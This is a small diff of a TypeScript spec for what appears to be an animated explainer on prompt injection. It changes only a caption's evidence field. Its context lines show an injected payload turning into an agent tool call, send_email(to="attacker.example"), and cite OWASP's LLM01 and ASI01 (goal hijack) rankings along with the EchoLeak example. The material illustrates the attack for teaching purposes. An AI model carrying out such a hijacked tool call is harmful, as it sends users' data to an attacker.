@@ -62,7 +62,7 @@ const spec: FlowSpec = {
         emit('tool', 'send_email(to="attacker.example")', { role: 'payload', at: [19, 9], maxWidth: 560 }),],
     },
     { caption: 'OWASP ranks prompt injection first, as LLM01 in its 2026 list for LLM apps.', do: [] },
-    { caption: "Goal hijack is ASI01 for agents, and OWASP's example is EchoLeak.", evidence: 'MEASURED', do: [] },
+    { caption: "Goal hijack is ASI01 for agents, and OWASP's example is EchoLeak.", do: [] },
   ],
 };
 
